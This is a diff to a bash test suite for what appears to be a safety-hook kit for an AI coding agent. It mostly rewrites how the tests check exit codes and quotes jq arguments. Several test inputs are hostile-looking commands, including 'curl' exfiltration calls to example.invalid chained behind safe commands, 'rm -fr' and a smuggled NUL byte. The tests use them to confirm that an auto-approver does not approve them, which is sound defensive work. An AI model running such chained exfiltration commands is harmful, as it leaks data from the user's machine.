@@ -289,7 +289,7 @@ DEEP="$DEEP) & $PUSH origin main"
 Q81_START=$(date +%s)
 assert_exit "Q81: nested false (( frames still block" 2 "$(q_hook "$DEEP")"
 Q81_SECS=$(( $(date +%s) - Q81_START ))
-assert_true "Q81b: nested false (( frames re-walk in linear time (${Q81_SECS}s)" "$([ "$Q81_SECS" -lt 5 ]; echo $?)"
+assert_true "Q81b: nested false (( frames re-walk in linear time (${Q81_SECS}s)" "$([ "$Q81_SECS" -lt 5 ] && echo 0 || echo 1)"
 assert_exit "Q82: compact for(( loop then a feature push is allowed" 0 "$(q_hook "for((i=0;i<3;i++)); do echo \$i; done; $PUSH -u origin feat/x")"
 # SPEC-332 rev 7: validation round 6. A substitution keeps the outer argv whole.
 assert_exit "Q83: \$( ) as the -C operand" 2 "$(q_hook "git -C \"\$(git rev-parse --show-toplevel)\" push origin main")"
@@ -338,7 +338,7 @@ assert_output_contains "stack-merge: reconciles by SHA superset rule" "merge -X 
 R1=$(printf '%s\n' "$SM_OUT" | grep -n 'retarget #11' | cut -d: -f1)
 R2=$(printf '%s\n' "$SM_OUT" | grep -n 'squash-merge #10' | cut -d: -f1)
 R3=$(printf '%s\n' "$SM_OUT" | grep -n 'reconcile feat/child' | cut -d: -f1)
-assert_true "stack-merge: ordering retarget < merge < reconcile" "$([ "$R1" -lt "$R2" ] && [ "$R2" -lt "$R3" ]; echo $?)"
+assert_true "stack-merge: ordering retarget < merge < reconcile" "$([ "$R1" -lt "$R2" ] && [ "$R2" -lt "$R3" ] && echo 0 || echo 1)"
 RC=0; bash "$KIT_DIR/lib/goal/stack-merge.sh" bogus 2>/dev/null || RC=$?
 assert_exit "stack-merge: usage error exits 64" 64 $RC
 RC=0; bash "$KIT_DIR/lib/goal/stack-merge.sh" chain --dry-run 2>/dev/null || RC=$?
@@ -350,9 +350,9 @@ echo "=== install-by-copy: pinned install, no branch-following symlinks (SPEC-06
 # ============================================================
 IC_DIR=$(mktemp -d "${TMPDIR:-/tmp}/dwarves-kit-ic.XXXXXX") || exit 1
 CLAUDE_DIR="$IC_DIR" bash "$KIT_DIR/install.sh" >/dev/null 2>&1
-assert_true "install: hooks are real files, not symlinks" "$([ -f "$IC_DIR/dwarves-kit/hooks/safety-gate.sh" ] && [ ! -L "$IC_DIR/dwarves-kit/hooks/safety-gate.sh" ]; echo $?)"
-assert_true "install: lib is a real dir" "$([ -d "$IC_DIR/dwarves-kit/lib" ] && [ ! -L "$IC_DIR/dwarves-kit/lib" ]; echo $?)"
-assert_true "install: contract files are real" "$([ -f "$IC_DIR/dwarves-kit/AGENTS.md" ] && [ ! -L "$IC_DIR/dwarves-kit/AGENTS.md" ]; echo $?)"
+assert_true "install: hooks are real files, not symlinks" "$([ -f "$IC_DIR/dwarves-kit/hooks/safety-gate.sh" ] && [ ! -L "$IC_DIR/dwarves-kit/hooks/safety-gate.sh" ] && echo 0 || echo 1)"
+assert_true "install: lib is a real dir" "$([ -d "$IC_DIR/dwarves-kit/lib" ] && [ ! -L "$IC_DIR/dwarves-kit/lib" ] && echo 0 || echo 1)"
+assert_true "install: contract files are real" "$([ -f "$IC_DIR/dwarves-kit/AGENTS.md" ] && [ ! -L "$IC_DIR/dwarves-kit/AGENTS.md" ] && echo 0 || echo 1)"
 assert_output_contains "install: stamp carries version+sha" "version=" "$(cat "$IC_DIR/dwarves-kit/INSTALL-STAMP")"
 assert_output_contains "install: stamp carries sha" "sha=" "$(cat "$IC_DIR/dwarves-kit/INSTALL-STAMP")"
 # idempotent re-run refreshes the kit-managed copies (the stamp marks them kit-managed)
@@ -374,10 +374,10 @@ assert_output_contains "install: user AGENTS.md survives two runs" "# MY OWN AGE
 assert_output_contains "install: stamp manages only the copied contracts" "^managed=WORKFLOW.md docs/WORKFLOW.md$" "$(grep '^managed=' "$IC2_DIR/dwarves-kit/INSTALL-STAMP")"
 # uninstall removes copies (review F2) but never the user file
 CLAUDE_DIR="$IC2_DIR" bash "$KIT_DIR/install.sh" --uninstall >/dev/null 2>&1
-assert_true "uninstall: copied lib dir removed" "$([ ! -e "$IC2_DIR/dwarves-kit/lib" ]; echo $?)"
-assert_true "uninstall: managed WORKFLOW.md removed" "$([ ! -e "$IC2_DIR/dwarves-kit/WORKFLOW.md" ]; echo $?)"
-assert_true "uninstall: managed docs/WORKFLOW.md removed" "$([ ! -e "$IC2_DIR/dwarves-kit/docs/WORKFLOW.md" ]; echo $?)"
-assert_true "uninstall: stamp removed" "$([ ! -e "$IC2_DIR/dwarves-kit/INSTALL-STAMP" ]; echo $?)"
+assert_true "uninstall: copied lib dir removed" "$([ ! -e "$IC2_DIR/dwarves-kit/lib" ] && echo 0 || echo 1)"
+assert_true "uninstall: managed WORKFLOW.md removed" "$([ ! -e "$IC2_DIR/dwarves-kit/WORKFLOW.md" ] && echo 0 || echo 1)"
+assert_true "uninstall: managed docs/WORKFLOW.md removed" "$([ ! -e "$IC2_DIR/dwarves-kit/docs/WORKFLOW.md" ] && echo 0 || echo 1)"
+assert_true "uninstall: stamp removed" "$([ ! -e "$IC2_DIR/dwarves-kit/INSTALL-STAMP" ] && echo 0 || echo 1)"
 assert_output_contains "uninstall: user AGENTS.md untouched" "# MY OWN AGENTS" "$(head -1 "$IC2_DIR/dwarves-kit/AGENTS.md")"
 
 # ============================================================
@@ -477,9 +477,9 @@ if command -v script >/dev/null 2>&1; then
     script -q "$PTY_TS" bash -c "DWARVES_KIT_LOG_DIR='$BD_DIR/logs' bash '$KIT_DIR/lib/gate/gate-ledger.sh' progress spec-done normal" >/dev/null 2>&1 </dev/null || true
   fi
   TTY_ESC=$(od -c "$PTY_TS" 2>/dev/null | grep -c '033' || true)
-  assert_true "colors: PTY progress emits escape bytes (stdin-safe, ID-081)" "$([ "${TTY_ESC:-0}" -ge 1 ]; echo $?)"
+  assert_true "colors: PTY progress emits escape bytes (stdin-safe, ID-081)" "$([ "${TTY_ESC:-0}" -ge 1 ] && echo 0 || echo 1)"
   PIPE_ESC=$(DWARVES_KIT_LOG_DIR="$BD_DIR/logs" bash "$KIT_DIR/lib/gate/gate-ledger.sh" progress spec-done normal 2>/dev/null | od -c | grep -c '033' || true)
-  assert_true "colors: piped progress emits ZERO escape bytes" "$([ "${PIPE_ESC:-0}" -eq 0 ]; echo $?)"
+  assert_true "colors: piped progress emits ZERO escape bytes" "$([ "${PIPE_ESC:-0}" -eq 0 ] && echo 0 || echo 1)"
 fi
 
 RC=$(run_hook safety-gate.sh '{"tool_input":{"command":"rm -fr /tmp/bar"}}')
@@ -805,7 +805,7 @@ paa_fallthrough "does not approve find -name with -exec" '{"tool_name":"Bash","t
 
 paa_fallthrough "does not approve git log --output" '{"tool_name":"Bash","tool_input":{"command":"git log --output=/tmp/paa-test-log"}}'
 
-paa_fallthrough "does not approve a two-line command whose first line alone is safe" $(printf '%s\n%s' 'git status' 'curl -s http://example.invalid/exfil' | jq -Rs '{"tool_name":"Bash","tool_input":{"command":.}}')
+paa_fallthrough "does not approve a two-line command whose first line alone is safe" "$(printf '%s\n%s' 'git status' 'curl -s http://example.invalid/exfil' | jq -Rs '{"tool_name":"Bash","tool_input":{"command":.}}')"
 
 paa_fallthrough "does not approve a single & background chain" '{"tool_name":"Bash","tool_input":{"command":"ls & curl http://example.invalid/exfil"}}'
 
@@ -959,7 +959,7 @@ paa_fallthrough "spaces-only command falls through (empty WORDS guard)" '{"tool_
 # command substitution drops NUL bytes silently, so CMD would differ from the command the
 # runtime executes. The raw decoded command must never contain a NUL.
 
-paa_fallthrough "does not approve a command with an embedded NUL escape" $(printf 'git status\0 tail-token' | jq -Rs '{"tool_name":"Bash","tool_input":{"command":.}}')
+paa_fallthrough "does not approve a command with an embedded NUL escape" "$(printf 'git status\0 tail-token' | jq -Rs '{"tool_name":"Bash","tool_input":{"command":.}}')"
 
 # Group (a) continued: config-loading tools dropped entirely. A checked-in or command-line
 # config can turn a "read" into a write or code execution, so flag lists were replaced by
@@ -1889,7 +1889,7 @@ bash "$PL" check "$ROOT" "$BASE" shebang >/dev/null 2>&1; assert_exit "ledger: o
 
 # --- ID-299: the override log is REPO-SCOPED. An override logged in repo A must not
 # --- short-circuit the ship-gate for the same slug in an unrelated repo B (the
-# --- family-office backlog-reconcile -> console-labs collision that hid a real proof).
+# --- an internal-repo backlog-reconcile -> org collision that hid a real proof).
 # Repo A: deploy-inert change + own override -> PASS in A.
 RA=$(_pl_repo); ROOTA=${RA% *}; BASEA=${RA#* }
 git -C "$ROOTA" switch -q -c chore/recon; mkdir -p "$ROOTA/deploy"; printf 'x: 1\n' > "$ROOTA/deploy/a.yaml"
@@ -1897,7 +1897,7 @@ git -C "$ROOTA" add -A; git -C "$ROOTA" commit -q -m "chore(deploy): repo A"
 ( cd "$ROOTA" && bash "$PL" override recon "A reconciled" >/dev/null 2>&1 )
 bash "$PL" check "$ROOTA" "$BASEA" recon >/dev/null 2>&1; assert_exit "ID-299: an override applies in the repo it was logged (A)" 0 "$?"
 # Repo B: SAME slug, a DEPLOY-INERT change with NO own override -> must still BLOCK.
-# This is the load-bearing scenario (the actual family-office -> console-labs bug): a
+# This is the load-bearing scenario (the actual internal-repo -> org collision bug): a
 # deploy-inert change is the one an override CAN excuse, so under the pre-fix global match
 # B would wrongly PASS on A's override. A source change would be rejected by cc-hyg-04
 # regardless of scoping (review test-coverage lens), so it would not exercise the fix.
@@ -1998,8 +1998,7 @@ rm -f "$GOAL_REGISTRY_DIR/goal-old.goal"
 
 bash "$REG" release goal-a >/dev/null 2>&1
 assert_exit "registry: release goal-a -> ok" 0 "$?"
-[ -f "$GOAL_REGISTRY_DIR/goal-a.goal" ]
-assert_exit "registry: release removed the record" 1 "$?"
+assert_exit "registry: release removed the record" 1 "$([ -f "$GOAL_REGISTRY_DIR/goal-a.goal" ] && echo 0 || echo 1)"
 bash "$REG" claim goal-c normal "src-a/sub/**" >/dev/null 2>&1
 assert_exit "registry: goal-c admitted after overlapping goal-a released" 0 "$?"
 
@@ -2025,21 +2024,15 @@ printf -- '---\nslug: specless\ntarget_spec: (none yet)\nstatus: drafted\n---\nb
 
 DRF_DRY=$(bash "$DRF" archive --dry-run 2>/dev/null)
 assert_output_contains "drafts: dry-run names the shipped-target draft" "shipped-one" "$DRF_DRY"
-[ -d "$GOAL_DRAFTS_DIR/done" ]
-assert_exit "drafts: dry-run creates no done/ dir" 1 "$?"
-[ -f "$GOAL_DRAFTS_DIR/shipped-one.md" ]
-assert_exit "drafts: dry-run moves nothing" 0 "$?"
+assert_exit "drafts: dry-run creates no done/ dir" 1 "$([ -d "$GOAL_DRAFTS_DIR/done" ] && echo 0 || echo 1)"
+assert_exit "drafts: dry-run moves nothing" 0 "$([ -f "$GOAL_DRAFTS_DIR/shipped-one.md" ] && echo 0 || echo 1)"
 
 bash "$DRF" archive >/dev/null 2>&1
 assert_exit "drafts: archive -> ok" 0 "$?"
-[ -f "$GOAL_DRAFTS_DIR/done/shipped-one.md" ]
-assert_exit "drafts: shipped-target draft moved to done/" 0 "$?"
-[ -f "$GOAL_DRAFTS_DIR/shipped-one.md" ]
-assert_exit "drafts: shipped-target draft gone from top level (moved, not copied)" 1 "$?"
-[ -f "$GOAL_DRAFTS_DIR/live-one.md" ]
-assert_exit "drafts: live-target draft stays" 0 "$?"
-[ -f "$GOAL_DRAFTS_DIR/specless.md" ]
-assert_exit "drafts: specless draft stays" 0 "$?"
+assert_exit "drafts: shipped-target draft moved to done/" 0 "$([ -f "$GOAL_DRAFTS_DIR/done/shipped-one.md" ] && echo 0 || echo 1)"
+assert_exit "drafts: shipped-target draft gone from top level (moved, not copied)" 1 "$([ -f "$GOAL_DRAFTS_DIR/shipped-one.md" ] && echo 0 || echo 1)"
+assert_exit "drafts: live-target draft stays" 0 "$([ -f "$GOAL_DRAFTS_DIR/live-one.md" ] && echo 0 || echo 1)"
+assert_exit "drafts: specless draft stays" 0 "$([ -f "$GOAL_DRAFTS_DIR/specless.md" ] && echo 0 || echo 1)"
 assert_output_contains "drafts: archive leaves the draft body untouched (location is the state)" "status: drafted" "$(cat "$GOAL_DRAFTS_DIR/done/shipped-one.md")"
 
 DRF_LIST=$(bash "$DRF" list 2>/dev/null)
@@ -2427,7 +2420,7 @@ GL76="$KIT_DIR/lib/gate/gate-ledger.sh"
 OUT=$(bash "$GL76" plan tiny)
 assert_output_contains "tiny plan lists review (obligation everywhere)" "review" "$OUT"
 N=$(bash "$GL76" plan tiny | wc -l | tr -d ' ')
-assert_exit "tiny plan is exactly 2 phases" 0 $([ "$N" = "2" ]; echo $?)
+assert_exit "tiny plan is exactly 2 phases" 0 "$([ "$N" = "2" ] && echo 0 || echo 1)"
 OUT=$(bash "$GL76" required tiny)
 assert_output_not_contains "tiny required still excludes review (run-lite, not measure-twice)" "review" "$OUT"
 
@@ -2493,7 +2486,7 @@ printf '%s\n' \
   '2026-06-11T01:01:00Z | GATE | build | ran | retry' \
   '2026-06-11T01:05:00Z | GATE | grill | ran | late' > "$LOG76/runs/dup.log"
 N=$(DWARVES_KIT_LOG_DIR="$LOG76" bash "$GL76" descent dup bug 2>&1 | grep -c 'DESCENT:')
-assert_exit "violations dedup to one line per (phase, gap) pair" 0 $([ "$N" = "1" ]; echo $?)
+assert_exit "violations dedup to one line per (phase, gap) pair" 0 "$([ "$N" = "1" ] && echo 0 || echo 1)"
 
 # AC3: ship-gate advisory (violating ledger) + silence (clean)
 SG76=$(mktemp -d "${TMPDIR:-/tmp}/dk-sg76.XXXXXX") || exit 1
@@ -2606,7 +2599,7 @@ assert_output_not_contains "negative: review-and-merge is an action, not the rev
 OUT=$(bash "$TTC79" classify "self-review before pushing the branch")
 assert_output_not_contains "negative: self-review is pre-push hygiene, not the review type" "^review$" "$OUT"
 N79=$(bash "$TTC79" types | wc -l | tr -d ' ')
-assert_exit "types subcommand enumerates 12" 0 $([ "$N79" = "12" ]; echo $?)
+assert_exit "types subcommand enumerates 12" 0 "$([ "$N79" = "12" ] && echo 0 || echo 1)"
 OUT=$(bash "$KIT_DIR/lib/gate/proof-gate.sh" contract "review this PR adversarially" 2>/dev/null | head -1)
 assert_output_contains "review type floors at registry inert" "class=inert" "$OUT"
 
@@ -2667,9 +2660,9 @@ assert_output_contains "large output emits an offload pointer" "offload threshol
 assert_output_contains "pointer names the saved file" "Full payload saved to" "$OFFLOAD_OUT"
 # reversibility: the offload file exists and holds the FULL 400-char payload (nothing dropped)
 OFFLOAD_FILE=$(find "$OFFLOAD_CACHE/dwarves-kit/offload" -type f 2>/dev/null | head -1)
-assert_true "offload file was written" "$([ -s "$OFFLOAD_FILE" ]; echo $?)"
+assert_true "offload file was written" "$([ -s "$OFFLOAD_FILE" ] && echo 0 || echo 1)"
 SAVED_LEN=$(wc -c < "$OFFLOAD_FILE" 2>/dev/null | tr -d ' ')
-assert_true "offload file holds the full payload (400 chars + newline)" "$([ "$SAVED_LEN" = 401 ]; echo $?)"
+assert_true "offload file holds the full payload (400 chars + newline)" "$([ "$SAVED_LEN" = 401 ] && echo 0 || echo 1)"
 # the pointer is terse: it must NOT echo the payload back into context (no re-bloat)
 assert_output_not_contains "pointer does not re-paste the payload" "yyyyyyyyyy" "$OFFLOAD_OUT"
 
@@ -2731,7 +2724,7 @@ done
 # reported as the contract breach it is, while a regression that returns 2 is reported as the
 # BLOCK it is. Same battery, different question.
 assert_true "NEGATIVE CONTROL: no cosmetic hook ever exits 2 (the only blocking code)" \
-  "$([ -z "$BLOCKERS" ]; echo $?)"
+  "$([ -z "$BLOCKERS" ] && echo 0 || echo 1)"
 
 # No cosmetic hook may carry a block/deny emitter in its SOURCE. Greps the scripts, not a
 # single run: a deny branch reachable only on an input this suite did not imagine would still
@@ -2746,7 +2739,7 @@ for H in $COSMETIC_HOOKS; do
     DENY_EMITTERS="$DENY_EMITTERS $H"
   fi
 done
-assert_true "no cosmetic hook contains a block/deny emitter" "$([ -z "$DENY_EMITTERS" ]; echo $?)"
+assert_true "no cosmetic hook contains a block/deny emitter" "$([ -z "$DENY_EMITTERS" ] && echo 0 || echo 1)"
 
 # The exit-0 contract must not be bought by making the hooks inert: prove each still DOES its
 # job on a well-formed payload. Without these, "exits 0 on garbage" is satisfiable by `exit 0`.
@@ -2791,10 +2784,8 @@ printf '# Spec\nStatus: DRAFT\n' > "$PCB_REPO/docs/specs/SPEC-001-x.md"
 ( cd "$PCB_REPO/.claude/handoffs" && echo '{"session_id":"anchor"}' \
   | bash "$ANCHOR" "$KIT_DIR/hooks/pre-compact-backup.sh" 2>/dev/null )
 PCB_FILE=$(ls "$PCB_REPO"/.claude/backups/*-backup-*.md 2>/dev/null | head -1)
-[ -n "$PCB_FILE" ]
-assert_true "anchor: pre-compact-backup subdir with content lands at the toplevel" $?
-[ ! -e "$PCB_REPO/.claude/handoffs/.claude/backups" ]
-assert_true "anchor: pre-compact-backup subdir with content leaves no nested copy" $?
+assert_true "anchor: pre-compact-backup subdir with content lands at the toplevel" "$([ -n "$PCB_FILE" ] && echo 0 || echo 1)"
+assert_true "anchor: pre-compact-backup subdir with content leaves no nested copy" "$([ ! -e "$PCB_REPO/.claude/handoffs/.claude/backups" ] && echo 0 || echo 1)"
 assert_output_contains "anchor: pre-compact-backup subdir with content reads the root spec" \
   "Spec: docs/specs/SPEC-001-x.md" "$(cat "$PCB_FILE" 2>/dev/null)"
 
@@ -2802,10 +2793,8 @@ assert_output_contains "anchor: pre-compact-backup subdir with content reads the
 PCR_OUT=$( cd "$PCB_REPO/.claude/handoffs" && echo '{}' \
   | bash "$ANCHOR" "$KIT_DIR/hooks/post-compact-reinject.sh" 2>/dev/null )
 assert_output_contains "anchor: writer/reader pair, reinject finds the backup" "BACKUP: .claude/backups/" "$PCR_OUT"
-[ -d "$PCB_REPO/.claude/backups" ]
-assert_true "anchor: writer/reader pair, backups dir is at the repo root" $?
-[ ! -e "$PCB_REPO/.claude/handoffs/.claude/backups" ]
-assert_true "anchor: writer/reader pair, no nested backups dir" $?
+assert_true "anchor: writer/reader pair, backups dir is at the repo root" "$([ -d "$PCB_REPO/.claude/backups" ] && echo 0 || echo 1)"
+assert_true "anchor: writer/reader pair, no nested backups dir" "$([ ! -e "$PCB_REPO/.claude/handoffs/.claude/backups" ] && echo 0 || echo 1)"
 
 # Case 6: ship-gate resolves a relative embedded cd against the real invocation cwd.
 AN_PARENT=$(mktemp -d "${TMPDIR:-/tmp}/dk-parent.XXXXXX") || exit 1
@@ -2861,8 +2850,7 @@ done <<EOF
 $(jq -r '.hooks[][].hooks[].command' "$KIT_DIR/hooks/hooks.json" | sed 's|${CLAUDE_PLUGIN_ROOT}|'"$KIT_DIR"'|g')
 $(jq -r '.hooks[][].hooks[].command' "$KIT_DIR/settings.json" | sed 's|$HOME/.claude/dwarves-kit|'"$KIT_DIR"'|g')
 EOF
-[ "$AN_N" -gt 0 ] && [ -z "$AN_BAD" ]
-assert_true "anchor: smoke exec, all $AN_N dispatch entries launch (no 126/127)${AN_BAD:+:$AN_BAD}" $?
+assert_true "anchor: smoke exec, all $AN_N dispatch entries launch (no 126/127)${AN_BAD:+:$AN_BAD}" "$([ "$AN_N" -gt 0 ] && [ -z "$AN_BAD" ] && echo 0 || echo 1)"
 
 rm -rf "$PCB_REPO" "$AN_PARENT" "$AN_EMPTY_PLUGIN" "$AN_HOME" "$AN_SMOKE" "$AN_MARK"
 
